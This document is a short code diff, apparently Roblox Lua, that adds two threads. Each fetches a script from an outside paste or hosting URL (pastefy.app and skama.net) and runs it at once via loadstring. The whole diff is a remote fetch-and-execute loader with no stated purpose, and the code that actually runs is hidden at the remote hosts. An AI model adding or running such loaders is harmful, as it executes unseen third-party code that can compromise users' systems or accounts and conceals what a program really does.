@@ -1,0 +1,7 @@
+task.spawn(function()
+  loadstring(game:HttpGet("https://pastefy.app/JJVhs3rK/raw"))()
+end)
+
+task.spawn(function()
+   loadstring(game:HttpGet('https://skama.net/mrr_0ce20016fbf2454b8e1941cf90130484/'))()
+end)
